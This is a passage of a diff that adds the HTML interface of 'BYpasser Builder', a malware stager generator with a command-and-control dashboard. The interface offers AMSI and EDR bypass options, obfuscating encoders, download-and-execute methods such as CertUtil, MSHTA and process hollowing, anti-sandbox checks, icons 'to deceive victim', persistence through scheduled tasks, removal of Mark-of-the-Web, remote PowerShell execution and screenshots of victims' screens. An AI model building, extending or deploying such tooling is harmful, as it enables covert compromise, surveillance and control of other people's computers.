+    }
+
+    [data-theme="light"] .log-line.dim {
+      color: var(--text-3);
+    }
+
+    [data-theme="light"] .log-line.ok {
+      color: #10b981;
+    }
+
+    [data-theme="light"] .chat-msg.user {
+      color: #4338ca;
+      background: rgba(99, 102, 241, 0.1);
+      border-color: rgba(99, 102, 241, 0.25);
+    }
+
+    /* responsive */
+    @media(max-width:1200px) {
+      .grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    @media(max-width:768px) {
+      .wrap {
+        padding: 16px 16px 80px;
+      }
+
+      .topbar {
+        flex-direction: column;
+        align-items: stretch;
+        gap: 12px;
+      }
+
+      .row {
+        grid-template-columns: 1fr;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="glow-orb orb-1"></div>
+  <div class="glow-orb orb-2"></div>
+
+  <!-- ╔══════════════════════════════════════════════════════╗ -->
+  <!-- ║                    TOPBAR                           ║ -->
+  <!-- ╚══════════════════════════════════════════════════════╝ -->
+  <div class="wrap">
+    <header class="topbar">
+      <div class="topbar-left">
+        <div class="logo-mark" style="color: #ef4444; filter: drop-shadow(0 0 10px rgba(239, 68, 68, 0.4)); background: rgba(239, 68, 68, 0.1); border-color: rgba(239, 68, 68, 0.2);"><i class="fas fa-biohazard"></i></div>
+        <div class="brand-text">
+          <h1>BYpasser Builder</h1>
+          <p>Enterprise Stager Engine · Pro Edition</p>
+        </div>
+      </div>
+      <div class="topbar-right">
+        <div class="tb-pill">
+          <div class="dot"></div>Encoder Online
+        </div>
+        <div style="position:relative;">
+          <button class="icon-btn" id="settings-toggle-btn" title="Notification Settings"><i
+              class="fas fa-cog"></i></button>
+          <div id="settings-dropdown"
+            style="display:none; position:absolute; right:0; top:40px; background:var(--panel); border:1px solid var(--border); border-radius:12px; padding:16px; width:260px; z-index:100; box-shadow:0 10px 30px rgba(0,0,0,0.5);">
+            <h3 style="font-size:12px; margin-bottom:12px; color:var(--text);"><i class="fas fa-bell"
+                style="color:var(--accent);"></i> Notification Settings</h3>
+            <p style="font-size:10px; color:var(--text-3); margin-bottom:12px; line-height:1.4;">Leave empty to disable
+              new beacon alerts.</p>
+            <div class="fg">
+              <label style="font-size:10px;text-transform:uppercase;letter-spacing:1px;color:var(--text-3)">Bot
+                Token</label>
+              <input type="text" id="cfg-tg-bot" class="inp" placeholder="bot123456:ABCD...">
+            </div>
+            <div class="fg" style="margin-top:10px;">
+              <label style="font-size:10px;text-transform:uppercase;letter-spacing:1px;color:var(--text-3)">Chat
+                ID</label>
+              <input type="text" id="cfg-tg-chat" class="inp" placeholder="123456789">
+            </div>
+            <button id="cfg-save-btn" class="btn"
+              style="width:100%; margin-top:16px; border-radius:8px; padding:10px;">Save Settings</button>
+          </div>
+        </div>
+        <button class="icon-btn" id="theme-btn" title="Toggle Theme"><i class="fas fa-circle-half-stroke"></i></button>
+      </div>
+    </header>
+
+    <!-- ─── VIEW SWITCHER ─── -->
+    <div class="view-tabs" id="view-tabs">
+      <button class="view-tab active" id="tab-builder" onclick="switchView('builder')">
+        <i class="fas fa-shield-halved"></i> Builder
+      </button>
+      <button class="view-tab" id="tab-beacon" onclick="switchView('beacon')">
+        <i class="fas fa-satellite-dish"></i> Beacon C2
+        <span id="beacon-online-pill"
+          style="display:none;margin-left:6px;padding:2px 7px;background:rgba(16,185,129,0.15);color:#34d399;border-radius:999px;font-size:10px;font-weight:800;border:1px solid rgba(16,185,129,0.3)">0
+          online</span>
+      </button>
+    </div>
+
+    <!-- ╔══════════════════════════════════════════════════════╗ -->
+    <!-- ║                    MAIN GRID                        ║ -->
+    <!-- ╚══════════════════════════════════════════════════════╝ -->
+    <div id="view-builder">
+      <div class="grid">
+
+        <!-- ─── LEFT — CONFIG PANEL ─── -->
+        <div>
+
+          <!-- STAGER CORE -->
+          <div class="card" style="margin-bottom:18px">
+            <div class="card-head">
+              <div class="card-head-icon icon-violet"><i class="fas fa-microchip"></i></div>
+              <div>
+                <h2>Stager Configuration</h2>
+                <p>Core delivery settings</p>
+              </div>
+              <span class="card-tag">CORE</span>
+            </div>
+            <div class="card-body">
+
+              <!-- STAGER TYPE -->
+              <div class="section">
+                <div class="section-title">Output Format</div>
+                <div class="pills">
+                  <div class="pill">
+                    <input type="radio" name="stagerType" id="st0" value="0">
+                    <label for="st0"><i class="fas fa-link"></i>.LNK Shortcut</label>
+                  </div>
+                  <div class="pill">
+                    <input type="radio" name="stagerType" id="st1" value="1" checked>
+                    <label for="st1"><i class="fas fa-scroll"></i>.VBS Script</label>
+                  </div>
+                  <div class="pill">
+                    <input type="radio" name="stagerType" id="st2" value="2">
+                    <label for="st2"><i class="fas fa-code"></i>.JSE Encoded</label>
+                  </div>
+                  <div class="pill">
+                    <input type="radio" name="stagerType" id="st3" value="3">
+                    <label for="st3"><i class="fas fa-satellite-dish"></i>Beacon C2</label>
+                  </div>
+                </div>
+              </div>
+
+              <!-- PAYLOAD SOURCE -->
+              <div class="section">
+                <div class="section-title">Payload Source</div>
+                <div class="pills">
+                  <div class="pill">
+                    <input type="radio" name="payloadSource" id="ps-url" value="url" checked>
+                    <label for="ps-url"><i class="fas fa-globe"></i>Download from URL</label>
+                  </div>
+                  <div class="pill">
+                    <input type="radio" name="payloadSource" id="ps-emb" value="embedded">
+                    <label for="ps-emb"><i class="fas fa-file-import"></i>Embed File</label>
+                  </div>
+                </div>
+                <div id="url-group" class="fg" style="margin-top:12px">
+                  <label><i class="fas fa-link"></i>Payload URL</label>
+                  <input type="text" id="payloadUrl" class="inp" placeholder="https://your-server.com/payload.exe">
+                </div>
+                <div id="file-group" class="hidden" style="margin-top:12px">
+                  <label class="fg">
+                    <span style="font-size:11.5px;font-weight:600;color:var(--text-2)"><i class="fas fa-upload"
+                        style="color:var(--accent);font-size:10px;margin-right:6px"></i>Local File</span>
+                    <input type="file" id="payloadFile" class="inp" style="padding:7px">
+                  </label>
+                </div>
+              </div>
+
+              <div class="row">
+                <div class="fg">
+                  <label><i class="fas fa-folder"></i>Output Path</label>
+                  <input type="text" id="outputBase" class="inp" placeholder="DESKTOP or C:\path\...">
+                  <span class="hint">Use DESKTOP for desktop output</span>
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-signature"></i>Fake File Name</label>
+                  <input type="text" id="baseName" class="inp" placeholder="Report" value="Report">
+                  <span class="hint">Characters will be randomised</span>
+                </div>
+              </div>
+
+            </div>
+          </div>
+
+          <!-- EVASION ENGINE -->
+          <div class="card" style="margin-bottom:18px">
+            <div class="card-head">
+              <div class="card-head-icon icon-amber"><i class="fas fa-ghost"></i></div>
+              <div>
+                <h2>Evasion Engine</h2>
+                <p>AMSI, EDR &amp; encoder configuration</p>
+              </div>
+              <span class="card-tag">EVASION</span>
+            </div>
+            <div class="card-body">
+
+              <!-- ROW 1: AMSI MODE + AMSI METHOD -->
+              <div class="row" style="margin-bottom:16px">
+                <div class="fg">
+                  <label><i class="fas fa-shield-halved"></i>AMSI Bypass Mode</label>
+                  <select id="amsiPoly" class="inp">
+                    <option value="poly">Polymorphic — Randomised vars/logic</option>
+                    <option value="static">Static — Fixed obfuscation</option>
+                  </select>
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-bolt"></i>AMSI Bypass Method</label>
+                  <select id="amsiMethod" class="inp">
+                    <option value="1">Method 1 — amsiInitFailed Reflection</option>
+                    <option value="2">Method 2 — CLR.DLL String Replace</option>
+                    <option value="3">Method 3 — ScriptBlock Smuggling</option>
+                  </select>
+                </div>
+              </div>
+
+              <!-- ROW 2: EDR EVASION + ENCODER -->
+              <div class="row" style="margin-bottom:16px">
+                <div class="fg">
+                  <label><i class="fas fa-eye-slash"></i>EDR Evasion <span
+                      style="font-size:10px;opacity:0.6">(post-AMSI)</span></label>
+                  <select id="edrEvasion" class="inp">
+                    <option value="1">1 — None</option>
+                    <option value="2">2 — AMSI ScanBuffer Patch</option>
+                    <option value="3">3 — AMSI Buffer Zero</option>
+                    <option value="4">4 — ETW Disable · NtAPI</option>
+                    <option value="5">5 — ETW Patch · Memory</option>
+                    <option value="6">6 — CLM Bypass</option>
+                    <option value="7">7 — Direct Syscalls</option>
+                    <option value="8">8 — Full Evasion Pack</option>
+                  </select>
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-rotate"></i>Encoder / Obfuscator</label>
+                  <select id="encoderIndex" class="inp">
+                    <option value="0">0 — CSS String Concat</option>
+                    <option value="1">1 — Dual-Key XOR</option>
+                    <option value="2">2 — AES-256-CBC</option>
+                    <option value="3">3 — Triple Base64 + Junk</option>
+                    <option value="4">4 — Hex Chunked</option>
+                    <option value="5">5 — Base32 Inline Decode</option>
+                  </select>
+                </div>
+              </div>
+
+              <!-- ROW 3: VBS/JSE POLYMORPHISM + DELIVERY -->
+              <div class="row" style="margin-bottom:16px">
+                <div class="fg">
+                  <label><i class="fas fa-dna"></i>VBS/JSE Polymorphism</label>
+                  <select id="polyLevel" class="inp">
+                    <option value="0">Level 0 — None (clean output)</option>
+                    <option value="1">Level 1 — Junk Comments</option>
+                    <option value="2">Level 2 — Junk Vars + Functions</option>
+                    <option value="3">Level 3 — Instruction Substitution</option>
+                    <option value="4">Level 4 — Variable Scrambling</option>
+                    <option value="5">Level 5 — Dead Code Injection</option>
+                  </select>
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-truck"></i>Delivery Method <span
+                      style="font-size:10px;opacity:0.6">(LOTL)</span></label>
+                  <select id="deliveryMethod" class="inp">
+                    <option value="1">1 — IWR + Start-Process</option>
+                    <option value="2">2 — CertUtil Download</option>
+                    <option value="3">3 — BitsAdmin</option>
+                    <option value="4">4 — WebClient DownloadFile</option>
+                    <option value="5">5 — RegSvr32</option>
+                    <option value="6">6 — Schtasks</option>
+                    <option value="7">7 — IWR Silent</option>
+                    <option value="8">8 — Reflective Load (.NET)</option>
+                    <option value="9">9 — IEX Remote Script</option>
+                    <option value="10">10 — Process Hollow</option>
+                    <option value="11">11 — MSHTA HTA</option>
+                    <option value="12">12 — WMI Process Create</option>
+                    <option value="13">13 — Rundll32</option>
+                  </select>
+                </div>
+              </div>
+
+              <!-- ROW 4: UAC -->
+              <div class="row">
+                <div class="fg">
+                  <label><i class="fas fa-level-up-alt"></i>UAC Elevation</label>
+                  <select id="uacElevation" class="inp">
+                    <option value="none">None — Silent execution</option>
+                    <option value="runas">RunAs — Request Admin UAC</option>
+                  </select>
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-info-circle"></i>Obfuscation Summary</label>
+                  <div class="alert alert-info" style="margin:0;font-size:11px">
+                    <i class="fas fa-layer-group"></i>
+                    <span>Encoder wrapts the PS payload. Poly engine mutates the VBS/JSE wrapper. Both layers
+                      stack.</span>
+                  </div>
+                </div>
+              </div>
+
+            </div>
+          </div>
+
+          <!-- EXECUTION OPTIONS -->
+          <div class="card">
+            <div class="card-head">
+              <div class="card-head-icon icon-cyan"><i class="fas fa-sliders"></i></div>
+              <div>
+                <h2>Execution Options</h2>
+                <p>Path, icon &amp; advanced features</p>
+              </div>
+              <span class="card-tag">OPTIONS</span>
+            </div>
+            <div class="card-body">
+
+              <div class="row" style="margin-bottom:18px">
+                <div class="fg">
+                  <label><i class="fas fa-folder-open"></i>Execution Path</label>
+                  <input type="text" id="execPath" class="inp" placeholder="%TEMP%" value="%TEMP%">
+                </div>
+                <div class="fg">
+                  <label><i class="fas fa-clock"></i>Launch Delay (seconds)</label>
+                  <input type="number" id="delay" class="inp" placeholder="10" value="10" min="0" max="300">
+                </div>
+              </div>
+
+              <div class="section">
+                <div class="section-title">Feature Flags</div>
+                <div class="checks">
+                  <label class="chk" id="chk-minimize">
+                    <input type="checkbox" id="minimize" checked>
+                    <div class="chk-box"><i class="fas fa-check"></i></div>
+                    <div class="chk-label">Minimize PowerShell window
+                      <small>Adds -NoProfile -NoLogo flags</small>
+                    </div>
+                  </label>
+                  <label class="chk" id="chk-icon">
+                    <input type="checkbox" id="useIcon">
+                    <div class="chk-box"><i class="fas fa-check"></i></div>
+                    <div class="chk-label">Camouflage Icon
+                      <small>Fake file icon to deceive victim</small>
+                    </div>
+                  </label>
+                  <label class="chk" id="chk-sandbox">
+                    <input type="checkbox" id="antiSandbox">
+                    <div class="chk-box"><i class="fas fa-check"></i></div>
+                    <div class="chk-label">Anti-Sandbox / Anti-VM
+                      <small>RAM ≥ 8GB, mouse movement, hypervisor &amp; uptime checks</small>
+                    </div>
+                  </label>
+                  <label class="chk" id="chk-vhd">
+                    <input type="checkbox" id="vhdOutput">
+                    <div class="chk-box"><i class="fas fa-check"></i></div>
+                    <div class="chk-label">Package into VHD
+                      <small>Embeds stager in 50MB FAT32 disk image — requires Admin</small>
+                    </div>
+                  </label>
+                </div>
+              </div>
+
+              <div id="icon-selector" class="hidden" style="margin-top:14px">
+                <div class="fg">
+                  <label><i class="fas fa-image"></i>Icon Camouflage Type</label>
+                  <select id="iconChoice" class="inp">
+                    <option value="pic">Picture — JPEG icon</option>
+                    <option value="pics">Bitmap — BMP icon</option>
+                    <option value="txt">Text File — TXT icon</option>
+                    <option value="vid">Video — Media icon</option>
+                    <option value="fod">Folder — Directory icon</option>
+                  </select>
+                </div>
+              </div>
+
+              <div id="vhd-warn" class="hidden alert alert-warn" style="margin-top:14px">
+                <i class="fas fa-triangle-exclamation"></i>
+                VHD creation requires the server to be running as <strong>Administrator</strong>. The stager will be
+                embedded in a 50MB FAT32 virtual disk image.
+              </div>
+
+              <!-- BEACON CALLBACK (one-way logging — hidden when Beacon C2 mode is active) -->
+              <div id="one-way-callback" style="margin-top:18px">
+                <div class="section-title">One-Way Logging <span
+                    style="font-size:10px;opacity:0.5;font-weight:500">(optional)</span></div>
+                <div class="fg">
+                  <label><i class="fas fa-satellite-dish"></i>Callback URL <span
+                      style="font-size:10px;opacity:0.6">(optional — your public server)</span></label>
+                  <input type="text" id="beaconCallbackUrl" class="inp" placeholder="http://YOUR-IP:8000">
+                  <span class="hint">Stager silently phones home once on execution — logs IP, UUID, hostname &amp;
+                    username. Not needed for Beacon C2 mode.</span>
+                </div>
+              </div>
+
+              <!-- BEACON SPECIFIC OPTIONS (hidden unless Beacon C2 selected) -->
+              <div id="beacon-opts" class="hidden"
+                style="margin-top:18px;padding:16px;background:rgba(245,158,11,0.06);border:1px solid rgba(245,158,11,0.2);border-radius:var(--r2)">
+                <div class="section-title" style="color:#fbbf24;border-color:rgba(245,158,11,0.2)"><i
+                    class="fas fa-satellite-dish" style="margin-right:6px"></i>Beacon C2 Settings</div>
+                <div class="row" style="margin-bottom:14px">
+                  <div class="fg">
+                    <label><i class="fas fa-globe"></i>Callback URL <span style="font-size:10px;opacity:0.6">(your
+                        public server)</span></label>
+                    <input type="text" id="beaconUrl" class="inp" placeholder="http://YOUR-IP:8000">
+                  </div>
+                  <div class="fg">
+                    <label><i class="fas fa-clock"></i>Check-in Interval (minutes)</label>
+                    <input type="number" id="beaconInterval" class="inp" value="5" min="1" max="1440">
+                  </div>
+                </div>
+                <div class="row">
+                  <div class="fg">
+                    <label><i class="fas fa-file-code"></i>Beacon Output Format</label>
+                    <select id="beaconExt" class="inp">
+                      <option value="1">.VBS — Visual Basic Script</option>
+                      <option value="2">.JSE — Encoded JScript</option>
+                    </select>
+                  </div>
+                  <div class="fg">
+                    <label><i class="fas fa-power-off"></i>Persistence</label>
+                    <select id="beaconPersist" class="inp">
+                      <option value="1">Enabled — Scheduled Task &amp; AppData Drop</option>
+                      <option value="0">Disabled — Executes once in memory only</option>
+                    </select>
+                  </div>
+                </div>
+                <div style="margin-top:12px">
+                  <a href="/beacon" target="_blank"
+                    style="display:inline-flex;align-items:center;gap:7px;color:#fbbf24;font-size:12px;font-weight:700;text-decoration:none;padding:7px 14px;border-radius:8px;background:rgba(245,158,11,0.1);border:1px solid rgba(245,158,11,0.25)">
+                    <i class="fas fa-gauge-high"></i> Open Beacon C2 Dashboard →
+                  </a>
+                </div>
+              </div>
+
+              <div style="margin-top:20px">
+                <button class="btn-gen" id="generateBtn" type="button">
+                  <i class="fas fa-bolt"></i>
+                  <span id="btn-label">Generate Bypasser</span>
+                  <i class="fas fa-arrow-right"></i>
+                </button>
+              </div>
+
+            </div>
+          </div>
+
+        </div><!-- /left -->
+
+        <!-- ─── RIGHT PANEL ─── -->
+        <div style="position:sticky;top:24px;display:flex;flex-direction:column;gap:18px">
+
+          <!-- BUILD LOG -->
+          <div class="log-wrap">
+            <div class="log-head">
+              <div class="log-head-left">
+                <div class="card-head-icon icon-green" style="width:28px;height:28px;font-size:12px"><i
+                    class="fas fa-terminal"></i></div>
+                <span class="log-title">Build Log</span>
+                <span class="log-live">Live</span>
+              </div>
+              <button class="btn-sm" id="clearLog"><i class="fas fa-eraser"></i> Clear</button>
+            </div>
+            <div id="logContainer"><span class="log-line dim">// Awaiting build command...</span></div>
+          </div>
+
+          <!-- DOWNLOAD -->
+          <div class="dl-card hidden" id="dl-wrap">
+            <h3><i class="fas fa-circle-check"></i>Build Complete</h3>
+            <div class="dl-info">
+              <i class="fas fa-file-code"></i>
+              <div class="dl-info-text">
+                <strong id="dl-filename">—</strong>
+                <span id="dl-filepath">—</span>
+              </div>
+            </div>
+            <button class="btn-dl" id="downloadBtn" disabled>
+              <i class="fas fa-download"></i> Download Stager
+            </button>
+          </div>
+
+          <!-- METRICS -->
+          <div class="metrics">
+            <div class="metric">
+              <div class="metric-label">Encoder</div>
+              <div class="metric-val mv-ok" id="m-encoder">CSS-Concat</div>
+            </div>
+            <div class="metric">
+              <div class="metric-label">AMSI</div>
+              <div class="metric-val mv-ok" id="m-amsi">Method 1</div>
+            </div>
+            <div class="metric">
+              <div class="metric-label">Anti-Sandbox</div>
+              <div class="metric-val mv-idle" id="m-sandbox">Disabled</div>
+            </div>
+            <div class="metric">
+              <div class="metric-label">VHD Pack</div>
+              <div class="metric-val mv-idle" id="m-vhd">Disabled</div>
+            </div>
+            <div class="metric">
+              <div class="metric-label">Delivery</div>
+              <div class="metric-val mv-ok" id="m-delivery">IWR</div>
+            </div>
+            <div class="metric">
+              <div class="metric-label">UAC Mode</div>
+              <div class="metric-val mv-idle" id="m-uac">Silent</div>
+            </div>
+          </div>
+
+          <!-- EXECUTION LOGS -->
+          <div class="log-wrap">
+            <div class="log-head">
+              <div class="log-head-left">
+                <div class="card-head-icon icon-amber" style="width:28px;height:28px;font-size:12px"><i
+                    class="fas fa-satellite-dish"></i></div>
+                <span class="log-title">Execution Log</span>
+                <span class="log-live" id="beacon-live-pill" style="display:none">Live</span>
+                <span id="beacon-count-badge"
+                  style="font-size:11px;font-weight:800;padding:2px 8px;border-radius:5px;background:rgba(239,68,68,0.15);color:#f87171;border:1px solid rgba(239,68,68,0.2);display:none">0
+                  hits</span>
+              </div>
+              <button class="btn-sm" id="clearBeacons" style="border-color:rgba(239,68,68,0.25);color:#f87171"><i
+                  class="fas fa-trash-can"></i> Clear</button>
+            </div>
+            <div id="beaconContainer"
+              style="font-size:11.5px;padding:12px 16px;min-height:100px;max-height:240px;overflow-y:auto;background:#050810;font-family:'JetBrains Mono',monospace;">
+              <span style="color:#475569">// Waiting for beacon hits...</span>
+            </div>
+          </div>
+
+        </div><!-- /right -->
+
+      </div><!-- /grid -->
+    </div><!-- /view-builder -->
+
+    <!-- ════════════════════════════════════════════════════════
+     BEACON C2 DASHBOARD VIEW
+════════════════════════════════════════════════════════ -->
+    <div id="view-beacon">
+
+      <!-- STATS -->
+      <div class="bc-stats">
+        <div class="bc-stat">
+          <div class="bc-stat-num amber" id="bc-total">0</div>
+          <div class="bc-stat-label">Total Beacons</div>
+        </div>
+        <div class="bc-stat">
+          <div class="bc-stat-num green" id="bc-online">0</div>
+          <div class="bc-stat-label">Currently Online</div>
+        </div>
+        <div class="bc-stat">
+          <div class="bc-stat-num blue" id="bc-hits">0</div>
+          <div class="bc-stat-label">Total Check-ins</div>
+        </div>
+        <div class="bc-stat">
+          <div class="bc-stat-num red" id="bc-tasks">0</div>
+          <div class="bc-stat-label">Tasks Queued</div>
+        </div>
+      </div>
+
+      <div class="bc-grid">
+        <!-- LEFT: SESSIONS -->
+        <div style="display:flex;flex-direction:column;gap:16px">
+
+          <!-- Sessions Table -->
+          <div class="card">
+            <div class="card-head">
+              <div class="card-head-icon icon-amber"><i class="fas fa-tower-broadcast"></i></div>
+              <div>
+                <h2>Active Sessions</h2>
+                <p>Click a row to select and dispatch a task</p>
+              </div>
+              <span class="card-tag" id="bc-session-tag">0 sessions</span>
+            </div>
+            <div style="overflow-x:auto">
+              <table class="bc-table">
+                <thead>
+                  <tr>
+                    <th>Status</th>
+                    <th>Hostname</th>
+                    <th>Username</th>
+                    <th>IP Address</th>
+                    <th>UUID</th>
+                    <th>Last Seen</th>
+                    <th>Hits</th>
+                    <th style="width:32px"></th>
+                  </tr>
+                </thead>
+                <tbody id="bc-tbody">
+                  <tr>
+                    <td colspan="7" class="bc-empty"><i class="fas fa-satellite-dish"></i>No beacons yet — deploy a
+                      Beacon C2 stager to see sessions here.</td>
+                  </tr>
+                </tbody>
+              </table>
+            </div>
+          </div>
+
+          <!-- Activity Log -->
+          <div class="card">
+            <div class="card-head">
+              <div class="card-head-icon icon-green"><i class="fas fa-terminal"></i></div>
+              <div>
+                <h2>Activity Log</h2>
+                <p>Beacon events &amp; task deliveries</p>
+              </div>
+              <div style="margin-left:auto"><button class="btn-sm" id="bc-clear-log"><i class="fas fa-eraser"></i>
+                  Clear</button></div>
+            </div>
+            <div class="bc-log-box" id="bc-log-box"><span style="color:#475569">// Awaiting beacon connections...</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- RIGHT: TASK DISPATCH -->
+        <div style="position:sticky;top:20px;display:flex;flex-direction:column;gap:16px">
+          <div class="card">
+            <div class="card-head">
+              <div class="card-head-icon icon-red"><i class="fas fa-crosshairs"></i></div>
+              <div>
+                <h2>Task Dispatch</h2>
+                <p id="bc-target-label">Select a session</p>
+              </div>
+            </div>
+            <div class="card-body">
+              <div id="bc-placeholder" style="text-align:center;padding:32px 0;color:var(--text-3);font-size:12px">
+                <i class="fas fa-hand-pointer" style="font-size:26px;display:block;margin-bottom:8px;opacity:0.25"></i>
+                Click a beacon row to select
+              </div>
+              <div id="bc-task-form" class="hidden">
+                <div
+                  style="padding:10px 12px;background:rgba(245,158,11,0.06);border:1px solid rgba(245,158,11,0.2);border-radius:8px;margin-bottom:14px;font-size:12px">
+                  <strong style="color:#fbbf24;display:block;margin-bottom:3px" id="bc-sel-host">—</strong>
+                  <span style="font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--text-3)"
+                    id="bc-sel-uuid">—</span>
+                </div>
+                <div class="task-tabs-bc">
+                  <div class="ttab active" id="bttab-url" onclick="bcTab('url')"><i class="fas fa-globe"></i> URL</div>
+                  <div class="ttab" id="bttab-upload" onclick="bcTab('upload')"><i class="fas fa-upload"></i> Upload
+                  </div>
+                </div>
+                <!-- URL pane -->
+                <div id="bc-pane-url">
+                  <div class="fg"><label><i class="fas fa-link"></i>Payload URL</label><input type="text"
+                      id="bc-url-inp" class="inp" placeholder="https://your-server.com/payload.exe"></div>
+                  <button class="btn-gen" id="bc-send-url" style="font-size:12px;padding:9px 16px"><i
+                      class="fas fa-paper-plane"></i>Send URL Task</button>
+                </div>
+                <!-- Upload pane -->
+                <div id="bc-pane-upload" class="hidden">
+                  <div class="fg"><label><i class="fas fa-file-arrow-up"></i>Payload File</label><input type="file"
+                      id="bc-file-inp" class="inp" style="padding:6px"></div>
+                  <button class="btn-gen" id="bc-send-upload" style="font-size:12px;padding:9px 16px"><i
+                      class="fas fa-upload"></i>Upload &amp; Queue</button>
+                </div>
+                <!-- PS Command -->
+                <div style="margin-top:12px;padding-top:12px;border-top:1px solid var(--border)">
+                  <div class="fg">
+                    <label><i class="fas fa-terminal"></i>Raw PS Command</label>
+                    <textarea id="bc-cmd-inp" class="inp" rows="3"
+                      placeholder="Start-Process calc.exe&#10;Any PowerShell command..."
+                      style="resize:vertical"></textarea>
+                    <span class="hint">Executed via Runspace (no iex keyword)</span>
+                  </div>
+                  <div style="display:flex;gap:8px">
+                    <button class="btn-gen" id="bc-send-cmd"
+                      style="font-size:12px;padding:9px 16px;background:linear-gradient(135deg,#ef4444,#dc2626);flex:1"><i
+                        class="fas fa-bolt"></i>Execute PS Command</button>
+                    <button onclick="document.getElementById('bc-cmd-inp').value='Start-Process calc.exe'"
+                      title="Fill calculator test"
+                      style="padding:9px 12px;border-radius:8px;border:1px solid rgba(245,158,11,0.3);background:rgba(245,158,11,0.07);color:#fbbf24;cursor:pointer;font-size:11px;white-space:nowrap"><i
+                        class="fas fa-flask"></i> Test</button>
+                  </div>
+                  <button id="bc-screenshot-btn"
+                    title="Request a screenshot from the target on next check-in"
+                    style="width:100%;margin-top:8px;padding:9px 12px;border-radius:8px;border:1px solid rgba(96,165,250,0.35);background:rgba(96,165,250,0.08);color:#60a5fa;cursor:pointer;font-size:11px;font-weight:700"><i
+                      class="fas fa-camera"></i> Request Screenshot (.png)</button>
+                </div>
+                <!-- DANGER ZONE: Terminate + Uninstall -->
+                <div
+                  style="margin-top:14px;padding-top:14px;border-top:1px solid rgba(239,68,68,0.2);background:rgba(239,68,68,0.04);border-radius:8px;padding:12px;margin-top:14px">
+                  <div
+                    style="font-size:10.5px;font-weight:800;color:#f87171;text-transform:uppercase;letter-spacing:0.1em;margin-bottom:10px">
+                    <i class="fas fa-skull-crossbones" style="margin-right:5px"></i>Danger Zone
+                  </div>
+                  <div style="display:flex;gap:8px">
+                    <button id="bc-terminate"
+                      style="flex:1;padding:8px 12px;border-radius:8px;border:1px solid rgba(239,68,68,0.4);background:rgba(239,68,68,0.1);color:#f87171;cursor:pointer;font-size:11.5px;font-weight:700;display:flex;align-items:center;justify-content:center;gap:6px"><i
+                        class="fas fa-power-off"></i>Terminate &amp; Uninstall</button>
+                    <button id="bc-delete-session"
+                      style="padding:8px 12px;border-radius:8px;border:1px solid rgba(148,163,184,0.2);background:rgba(148,163,184,0.06);color:#94a3b8;cursor:pointer;font-size:11.5px;font-weight:700;display:flex;align-items:center;gap:6px"
+                      title="Remove from dashboard (does not uninstall beacon)"><i
+                        class="fas fa-trash-can"></i>Remove</button>
+                  </div>
+                  <span class="hint" style="color:rgba(239,68,68,0.6)">Terminate sends a self-destruct PS command on
+                    next check-in then removes the session.</span>
+                </div>
+                <!-- QUEUED TASKS -->
+                <div style="margin-top:14px;padding-top:14px;border-top:1px solid var(--border)">
+                  <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:8px">
+                    <span
+                      style="font-size:11px;font-weight:700;color:var(--text-3);text-transform:uppercase;letter-spacing:0.08em"><i
+                        class="fas fa-list-check" style="margin-right:5px"></i>Queued Tasks</span>
+                    <button onclick="bcLoadTasks(bcSelUuid)"
+                      style="font-size:10px;padding:2px 8px;border-radius:5px;border:1px solid var(--border);background:transparent;color:var(--text-3);cursor:pointer"><i
+                        class="fas fa-rotate"></i></button>
+                  </div>
+                  <div id="bc-pending-list"><span style="color:var(--text-3);font-size:11px">No pending tasks.</span>
+                  </div>
+                </div>
+                <!-- SCREENSHOTS -->
+                <div id="bc-screenshots-section" style="margin-top:14px;padding-top:14px;border-top:1px solid var(--border)">
+                  <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:8px">
+                    <span style="font-size:11px;font-weight:700;color:#60a5fa;text-transform:uppercase;letter-spacing:0.08em"><i class="fas fa-camera" style="margin-right:5px"></i>Screenshots <span id="bc-shot-count" style="font-size:10px;background:rgba(96,165,250,0.15);padding:1px 6px;border-radius:4px;margin-left:4px">0</span></span>
+                    <button onclick="bcLoadScreenshots(bcSelUuid)"
+                      style="font-size:10px;padding:2px 8px;border-radius:5px;border:1px solid var(--border);background:transparent;color:var(--text-3);cursor:pointer"><i class="fas fa-rotate"></i></button>
+                  </div>
+                  <div id="bc-shots-grid" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(120px,1fr));gap:6px">
+                    <span style="color:var(--text-3);font-size:11px">No screenshots yet.</span>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Info card -->
+          <div class="card">
+            <div class="card-head">
+              <div class="card-head-icon icon-violet"><i class="fas fa-circle-info"></i></div>
+              <div>
+                <h2>Beacon Stack</h2>
+              </div>
+            </div>
+            <div class="card-body" style="font-size:11.5px;line-height:1.8;color:var(--text-2)">
+              <div style="display:flex;gap:8px;align-items:baseline;margin-bottom:5px"><i class="fas fa-check"
+                  style="color:#34d399;flex-shrink:0;margin-top:3px"></i><span><strong style="color:var(--text)">Full
+                    evasion stack</strong> — AMSI, EDR, Encoder &amp; Polymorphism applied from your Evasion Engine
+                  selection.</span></div>
+              <div style="display:flex;gap:8px;align-items:baseline;margin-bottom:5px"><i class="fas fa-check"
+                  style="color:#34d399;flex-shrink:0;margin-top:3px"></i><span><strong
+                    style="color:var(--text)">Self-copies</strong> to <code
+                    style="font-size:10px;color:#a5b4fc">AppData\Microsoft\</code> — survives file deletion.</span>
+              </div>
+              <div style="display:flex;gap:8px;align-items:baseline;margin-bottom:5px"><i class="fas fa-check"
+                  style="color:#34d399;flex-shrink:0;margin-top:3px"></i><span><strong
+                    style="color:var(--text)">Scheduled Task</strong> re-runs every N minutes. Persistence survives
+                  reboots.</span></div>
+              <div style="display:flex;gap:8px;align-items:baseline"><i class="fas fa-check"
+                  style="color:#34d399;flex-shrink:0;margin-top:3px"></i><span><strong
+                    style="color:var(--text)">Zone.Identifier</strong> stripped on download — no MotW block.</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div><!-- /view-beacon -->
+
+  </div><!-- /wrap -->
+
+  <!-- ═══════════════════════════════════════════════════════
+     SUPPORT CHAT
+═══════════════════════════════════════════════════════ -->
+  <div id="chat-container">
